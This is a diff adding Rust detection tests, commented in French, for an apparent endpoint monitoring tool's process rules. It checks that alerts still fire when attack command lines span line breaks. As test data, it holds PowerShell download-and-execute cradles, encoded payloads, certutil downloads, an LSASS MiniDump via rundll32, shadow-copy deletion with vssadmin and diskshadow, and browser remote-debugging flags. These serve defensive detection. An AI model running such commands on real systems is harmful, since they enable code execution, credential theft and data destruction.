@@ -3093,3 +3093,173 @@ fn adresse_publique_exposee_seulement_avec_passerelle() {
     assert!(!exposee(&ip("172.16.5.4"), true));
     assert!(!exposee(&ip("10.0.0.5"), true));
 }
+
+/// Saut de ligne dans la ligne de commande, entre l'interpréteur et le motif ou au milieu du motif : `.` ne le franchit
+/// pas. Lu quand même quand le programme est celui que la règle vise (PowerShell par son image, son nom d'origine ou le
+/// premier mot de la ligne ; navigateur ; outil) : mêmes alerte, code et techniques que sur une seule ligne
+#[test]
+fn prc_saut_de_ligne_dans_la_commande() {
+    use crate::processus::{alerte_processus, suspicion_regle, InfoProcessus};
+    let b64 = "SQBFAFgA".repeat(8);
+    let pwsh = r"C:\Program Files\PowerShell\7\pwsh.exe";
+    for saut in ["\n", "\r\n", "\n\n", "\r", "\t\n ", "\u{b}", "\u{2028}"] {
+        let telecharge = [
+            format!("powershell -c \"$a=1{saut}(New-Object Net.WebClient).DownloadString('http://203.0.113.5/a')\""),
+            format!("powershell -c \"{saut}irm https://203.0.113.5/a.ps1 | iex\""),
+            // Saut de ligne au milieu du motif
+            format!("powershell -c \"irm https://203.0.113.5/a.ps1 |{saut} iex\""),
+            format!("powershell -c \"iex ({saut}irm 203.0.113.5/a.ps1)\""),
+            format!("powershell -c \"iwr -UseBasicParsing {saut} https://203.0.113.5/a.exe -OutFile a.exe\""),
+            format!("powershell -w hidden -c \"$a=1{saut}iex $s\""),
+            // Premier mot choisi par qui lance (D-12) : l'image suffit
+            format!("x -c \"$a=1{saut}Invoke-Expression $s\""),
+        ];
+        let obscurci = [format!("powershell -c \"$a=1{saut}[Convert]::FromBase64String($x)\""), format!("x -WorkingDirectory \"a{saut}b\" -enc {b64}")];
+        for image in [POWERSHELL, pwsh, r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell_ise.exe"] {
+            for (lignes, code, mitre) in [(&telecharge[..], "PRC-002:telecharge", "T1059.001"), (&obscurci[..], "PRC-002:obscurci", "T1059.001 / T1027")] {
+                for ligne in lignes {
+                    let a = alerte_processus(1, &InfoProcessus::pour_test(image, Some(ligne), Some(EXPLORATEUR))).unwrap_or_else(|| panic!("{image} : {ligne:?}"));
+                    assert_eq!((a.regle.as_str(), a.niveau.as_str(), a.comportement.as_str(), a.mitre.as_str()), ("PRC-002", "Alerte", code, mitre), "{image} : {ligne:?}");
+                }
+            }
+        }
+        // Copie renommée reconnue par Sysmon ; commande d'un démarrage automatique (premier mot)
+        let p = InfoProcessus::pour_test(r"C:\Users\Public\p.exe", Some(&telecharge[0]), Some(EXPLORATEUR)).avec_nom_origine("PowerShell.EXE");
+        assert_eq!(alerte_processus(1, &p).expect("copie renommée").comportement, "PRC-002:telecharge");
+        assert_eq!(suspicion_regle(&telecharge[0]).map(|(_, id)| id), Some("PRC-002"), "{saut:?}");
+        assert_eq!(suspicion_regle(&format!("\"{pwsh}\" -c \"$a=1{saut}Invoke-Expression $s\"")).map(|(_, id)| id), Some("PRC-002"), "{saut:?}");
+        // PRC-003, PRC-004 et PRC-005 : programme visé, sa propre ligne
+        let cas = [
+            ("certutil", format!("CRT -f \"a{saut}b\" https://203.0.113.5/a a"), "PRC-003", "Alerte"),
+            ("rundll32", format!("R32 C:\\Windows\\System32\\CSV.dll,{saut}MiniDump 624 C:\\Users\\Public\\l.dmp full"), "PRC-003", "Critique"),
+            ("vssadmin", format!("VSS resize shadowstorage /for=c: \"{saut}\" /maxsize=401MB"), "PRC-005", "Critique"),
+        ];
+        for (programme, ligne, regle, niveau) in cas {
+            let image = format!(r"C:\Windows\System32\{programme}.exe");
+            assert_eq!(regle_processus(&image, Some(&outils_poses(&ligne)), Some(EXPLORATEUR)), regle_et_niveau(regle, niveau), "{ligne:?}");
+        }
+        // Texte passé à diskshadow par un tube, sur plusieurs lignes
+        let ds = outils_poses(&format!("powershell -c \"'delete shadows all{saut}' | DSH\""));
+        assert_eq!(regle_processus(POWERSHELL, Some(&ds), Some(EXPLORATEUR)), regle_et_niveau("PRC-005", "Critique"), "{ds:?}");
+        // Chemin sans guillemets : le navigateur est reconnu par l'image
+        for ligne in [format!("\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" \"a{saut}b\" --remote-debugging-port=9222"),
+                      format!("C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe \"a{saut}b\" --remote-debugging-pipe")] {
+            assert_eq!(regle_processus(r"C:\Program Files\Google\Chrome\Application\chrome.exe", Some(&ligne), Some(EXPLORATEUR)), regle_et_niveau("PRC-004", "Alerte"), "{ligne:?}");
+        }
+        let yandex = r"C:\Users\x\AppData\Local\Yandex\YandexBrowser\Application\browser.exe";
+        assert_eq!(regle_processus(yandex, Some(&format!("\"{yandex}\" \"a{saut}b\" --remote-debugging-port=9222")), Some(EXPLORATEUR)), regle_et_niveau("PRC-004", "Alerte"));
+    }
+}
+
+/// Saut de ligne, cas négatifs : un autre programme qui porte l'interpréteur sur une ligne et le motif sur une autre
+/// n'alerte pas plus qu'avant ; PowerShell ou un navigateur sur plusieurs lignes sans motif, rien
+#[test]
+fn prc_saut_de_ligne_negatif() {
+    let bash = r"C:\Program Files\Git\usr\bin\bash.exe";
+    let git = r"C:\Program Files\Git\cmd\git.exe";
+    let cmd = r"C:\Windows\System32\cmd.exe";
+    for saut in ["\n", "\r\n", "\n\n"] {
+        let cas = [
+            (bash, format!("bash -c \"powershell -File a.ps1{saut}grep -n Invoke-Expression notes.md\"")),
+            (bash, format!("bash -c \"echo pwsh{saut}curl https://203.0.113.5/a | grep iex\"")),
+            (git, format!("git commit -m \"powershell : corrige{saut}{saut}iex et irm https://203.0.113.5 dans la documentation\"")),
+            (cmd, format!("cmd /c echo powershell{saut}Invoke-Expression")),
+            (bash, format!("bash -c \"chrome.exe x{saut}echo --remote-debugging-port\"")),
+            (git, format!("git commit -m \"lance chrome.exe {saut}avec --remote-debugging-port=9222\"")),
+            (bash, outils_poses(&format!("bash -c \"echo CSV{saut}echo minidump\""))),
+            (bash, outils_poses(&format!("bash -c \"echo delete shadows{saut} | DSH\""))),
+            (POWERSHELL, format!("powershell -c \"$a=1{saut}Get-Date{saut}Get-ChildItem\"")),
+            (POWERSHELL, format!("powershell -c \"Write-Host https://203.0.113.5{saut}Get-Date\"")),
+            (POWERSHELL, outils_poses(&format!("powershell -c \"DSH list shadows all{saut}Get-Date\""))),
+            (r"C:\Windows\System32\certutil.exe", outils_poses(&format!("CRT -store \"a{saut}b\" My"))),
+            (r"C:\Program Files\Google\Chrome\Application\chrome.exe", format!("chrome.exe \"a{saut}b\" --profile-directory=Default")),
+            (r"C:\Outils\browser.exe", format!("C:\\Outils\\browser.exe \"a{saut}b\" --remote-debugging-port=9222")),
+        ];
+        for (image, ligne) in cas {
+            assert_eq!(regle_processus(image, Some(&ligne), Some(EXPLORATEUR)), None, "{image} : {ligne:?}");
+        }
+    }
+    // Témoin : le même texte d'un autre programme, sur une seule ligne, alerte comme avant (limite de PRC-002, inchangée)
+    assert_eq!(regle_processus(bash, Some("bash -c \"powershell -File a.ps1; grep -n Invoke-Expression notes.md\""), Some(EXPLORATEUR)),
+               regle_et_niveau("PRC-002", "Alerte"));
+    crate::tests::torturer_texte("powershell -c \"a\nirm https://203.0.113.5 |\r\n iex\"", &mut |t| {
+        let _ = crate::processus::suspicions_regles(t);
+        let _ = regle_processus(POWERSHELL, Some(t), Some(EXPLORATEUR));
+    });
+}
+
+/// Relecture, 1.1 : le texte passé à diskshadow par un tube n'est lu par-dessus les sauts de ligne que pour PowerShell (cmd
+/// arrête sa commande au saut de ligne, et le texte peut être un simple echo), hors d'une ligne de commentaire
+#[test]
+fn prc_005_diskshadow_plusieurs_lignes_powershell_seulement() {
+    let cmd = r"C:\Windows\System32\cmd.exe";
+    let pwsh = r"C:\Program Files\PowerShell\7\pwsh.exe";
+    for saut in ["\n", "\r\n", "\n\n"] {
+        for ligne in [format!("cmd /c \"echo delete shadows{saut}x | DSH\""), format!("cmd /c \"echo delete shadows all{saut}& DSH /s s.txt\"")] {
+            assert_eq!(regle_processus(cmd, Some(&outils_poses(&ligne)), Some(EXPLORATEUR)), None, "{ligne:?}");
+        }
+        for image in [POWERSHELL, pwsh] {
+            for ligne in [format!("powershell -c \"$x=1{saut}# ne jamais lancer delete shadows{saut}Get-Content s.txt | DSH\""),
+                          format!("powershell -c \"$x=1{saut}   #delete shadows : interdit{saut}& DSH /s lecture.txt\"")] {
+                assert_eq!(regle_processus(image, Some(&outils_poses(&ligne)), Some(EXPLORATEUR)), None, "{ligne:?}");
+            }
+            for ligne in [format!("powershell -c \"'delete shadows all{saut}' | DSH\""), format!("powershell -c \"@'{saut}delete shadows all{saut}'@ | DSH\""),
+                          format!("powershell -c \"$s='set context persistent{saut}delete shadows all{saut}exit'{saut}$s | DSH\"")] {
+                assert_eq!(regle_processus(image, Some(&outils_poses(&ligne)), Some(EXPLORATEUR)), regle_et_niveau("PRC-005", "Critique"), "{ligne:?}");
+            }
+        }
+    }
+    // Sur une seule ligne, cmd et PowerShell : comme avant
+    for (image, ligne) in [(cmd, "cmd /c echo delete shadows all | DSH"), (POWERSHELL, "powershell -c \"'delete shadows all' | DSH\"")] {
+        assert_eq!(regle_processus(image, Some(&outils_poses(ligne)), Some(EXPLORATEUR)), regle_et_niveau("PRC-005", "Critique"), "{ligne}");
+    }
+}
+
+/// Relecture, 1.3 : le milieu d'un motif de PRC-002 (`-w h … http`, `iex … $`, `irm … https`) franchit trois sauts de ligne
+/// au plus (une suite de lignes vides en compte un) : deux mots éloignés d'un long script ne font pas un motif
+#[test]
+fn prc_002_milieu_du_motif_borne() {
+    let loin = "\r\nGet-Date".repeat(6);
+    for ligne in [format!("powershell -w hidden -c \"$a=1{loin}\r\nStart-Process https://intranet.local\""),
+                  format!("powershell -c \"Get-Help irm{loin}\r\nWrite-Host https://intranet.local\""),
+                  format!("powershell -c \"Write-Host https://intranet.local{loin}\r\nGet-Help iex\""),
+                  format!("powershell -c \"Get-Help iex{loin}\r\n$a=1\"")] {
+        assert_eq!(regle_processus(POWERSHELL, Some(&ligne), Some(EXPLORATEUR)), None, "{ligne:?}");
+    }
+    // Frontière : trois sauts au milieu du motif, vu ; quatre, caché (limite écrite)
+    for (sauts, attendu) in [(3, Some("PRC-002")), (4, None)] {
+        let ligne = format!("powershell -c \"iex ({}irm 203.0.113.5/a)\"", "\r\n #".repeat(sauts));
+        assert_eq!(regle_processus(POWERSHELL, Some(&ligne), Some(EXPLORATEUR)).map(|x| x.0).as_deref(), attendu, "{sauts} sauts");
+    }
+    // Attaques courantes écrites sur plusieurs lignes : vues, l'interpréteur aussi loin qu'on veut du motif
+    for ligne in [format!("powershell -c \"$a=1{loin}\r\niex (irm 203.0.113.5/a)\""),
+                  format!("powershell -c \"$c = irm 203.0.113.5/a{loin}\r\niex $c\""),
+                  "powershell -c \"iex (\r\n  irm `\r\n  -Uri `\r\n  203.0.113.5/a)\"".into(),
+                  "powershell -c \"iwr `\r\n -UseBasicParsing `\r\n -Uri https://203.0.113.5/a.exe `\r\n -OutFile a.exe\"".into(),
+                  format!("powershell -c \"irm 203.0.113.5/a |{}iex\"", "\r\n".repeat(40)),
+                  "powershell -w hidden -c \"$a=1\r\n$b=2\r\niex $a\"".into()] {
+        let a = crate::processus::alerte_processus(1, &crate::processus::InfoProcessus::pour_test(POWERSHELL, Some(&ligne), Some(EXPLORATEUR)));
+        assert_eq!(a.map(|a| a.comportement), Some("PRC-002:telecharge".into()), "{ligne:?}");
+    }
+}
+
+/// Relecture, 1.2 : effets du franchissement. L'empreinte d'une ligne sur plusieurs lignes gagne les motifs vus au-delà du
+/// saut de ligne (une exception posée avant ne s'applique plus, sens prudent) ; celle d'une ligne seule ne change pas ;
+/// une connexion de ce PowerShell gagne l'indice « ligne-commande » de RES-002 (3 points, le seuil de la règle)
+#[test]
+fn prc_002_plusieurs_lignes_empreinte_et_indice_res_002() {
+    use crate::moniteur::{codes_flux, regle_flux, score_flux, IndicesFlux};
+    let alerte = |l: &str| crate::processus::alerte_processus(1, &crate::processus::InfoProcessus::pour_test(POWERSHELL, Some(l), Some(EXPLORATEUR))).expect("PRC-002");
+    let avant = "powershell -c [Convert]::FromBase64String($x)";
+    let apres = alerte(&format!("{avant}\r\nInvoke-Expression $s"));
+    assert_eq!((alerte(avant).comportement.as_str(), apres.comportement.as_str()), ("PRC-002:obscurci", "PRC-002:obscurci,telecharge"));
+    let empreinte = |a: &crate::commun::Alerte| crate::apprentissage::signature_avec(a, "éditeur");
+    assert_ne!(empreinte(&alerte(avant)), empreinte(&apres));
+    for (ligne, attendu) in [("powershell -c \"$a=1\r\nInvoke-Expression $s\"", true), ("powershell -c \"$a=1\r\nGet-Date\"", false),
+                             ("bash -c \"echo powershell\r\necho Invoke-Expression\"", false)] {
+        let i = IndicesFlux { suspicion_ligne: crate::processus::suspicion(ligne), ..indices_banals() };
+        let score = score_flux(&i).0;
+        assert_eq!((codes_flux(&i).contains("ligne-commande"), score), (attendu, if attendu { 3 } else { 0 }), "{ligne:?}");
+        assert_eq!(regle_flux(false, true, false, score) == Some("RES-002"), attendu, "{ligne:?}");
+    }
+}
